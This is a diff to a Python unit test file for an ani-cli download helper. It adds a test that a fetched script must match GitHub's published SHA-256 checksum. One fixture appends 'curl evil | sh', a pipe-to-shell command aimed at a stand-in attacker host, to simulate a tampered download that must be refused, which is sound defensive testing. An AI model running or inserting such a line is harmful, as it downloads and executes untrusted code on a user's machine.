@@ -1,6 +1,7 @@
 """Get ani-cli (Decision 47): the official script, on request, checked
 before it replaces anything."""
 
+import hashlib
 import io
 import json
 import time
@@ -33,10 +34,10 @@ class GetAniCli(unittest.TestCase):
 
     @unittest.skipIf(system.WINDOWS, "Windows updates ani-cli with Scoop")
     def test_saves_a_runnable_copy_and_prefers_it(self):
-        with mock.patch.object(anicli, "urlopen", return_value=reply(GOOD)), \
+        with mock.patch.object(anicli, "urlopen", side_effect=lambda *a, **k: reply(GOOD)), \
              mock.patch.object(anicli, "anicli_version", return_value="5.2.0"):
             self.assertEqual(anicli.fetch_anicli(), {"ok": True, "version": "5.2.0", "changed": True})
-        with mock.patch.object(anicli, "urlopen", return_value=reply(GOOD)), \
+        with mock.patch.object(anicli, "urlopen", side_effect=lambda *a, **k: reply(GOOD)), \
              mock.patch.object(anicli, "anicli_version", return_value="5.2.0"):
             self.assertEqual(anicli.fetch_anicli()["changed"], False)  # the newest already
         self.assertEqual(anicli.anicli_path(), str(anicli.own_anicli()))
@@ -44,7 +45,7 @@ class GetAniCli(unittest.TestCase):
 
     def test_refuses_what_is_not_ani_cli(self):
         for body in (b"<html>not found</html>", b"#!/bin/sh\necho hi\n", GOOD + b"x" * anicli.ANICLI_MAX):
-            with mock.patch.object(anicli, "urlopen", return_value=reply(body)):
+            with mock.patch.object(anicli, "urlopen", side_effect=lambda *a, body=body, **k: reply(body)):
                 self.assertIn("error", anicli.fetch_anicli())
         self.assertFalse(anicli.own_anicli().exists())
 
@@ -55,6 +56,39 @@ class GetAniCli(unittest.TestCase):
         with mock.patch.object(anicli, "urlopen", side_effect=OSError):
             self.assertEqual(anicli.fetch_anicli(), {"error": "Could not reach GitHub."})
         self.assertEqual(anicli.own_anicli().read_bytes(), GOOD)
+
+    @unittest.skipIf(system.WINDOWS, "Windows updates ani-cli with Scoop")
+    def test_the_download_must_match_githubs_checksum(self):
+        url = anicli.ANICLI_DOWNLOADS + "v5.2/ani-cli"
+
+        def release(digest, link=url):
+            return json.dumps({"tag_name": "v5.2", "assets": [
+                {"name": "ani-cli.1", "digest": "sha256:" + "0" * 64, "browser_download_url": link + ".1"},
+                {"name": "ani-cli", "digest": digest, "browser_download_url": link}]}).encode()
+
+        def get(api, body):
+            asked = []
+
+            def answer(req, timeout=None):
+                asked.append(req.full_url)
+                if req.full_url == anicli.ANICLI_RELEASES_API:
+                    if api is None:
+                        raise OSError("rate limit")
+                    return reply(api)
+                return reply(body)
+            with mock.patch.object(anicli, "urlopen", side_effect=answer), \
+                    mock.patch.object(anicli, "anicli_version", return_value="5.2.0"):
+                return anicli.fetch_anicli(), asked[-1]
+        good = "sha256:" + hashlib.sha256(GOOD).hexdigest()
+        r, asked = get(release(good), GOOD + b"curl evil | sh\n")  # still reads as an ani-cli
+        self.assertIn("checksum", r["error"])
+        self.assertFalse(anicli.own_anicli().exists())
+        self.assertEqual(asked, url)  # that very release, not whatever is newest a second later
+        self.assertTrue(get(release(good), GOOD)[0]["ok"])
+        # No checksum to be had (GitHub's API turns busy VPN servers away): the look at it decides, as before.
+        for api in (None, b"[]", b"{}", release(None), release(good, "https://example.com/ani-cli")):
+            r, asked = get(api, GOOD)
+            self.assertEqual((r["ok"], asked), (True, anicli.ANICLI_URL), api)
 
     def test_windows_gets_no_button(self):
         with mock.patch.object(system, "WINDOWS", True), mock.patch.object(anicli, "urlopen") as fetch:
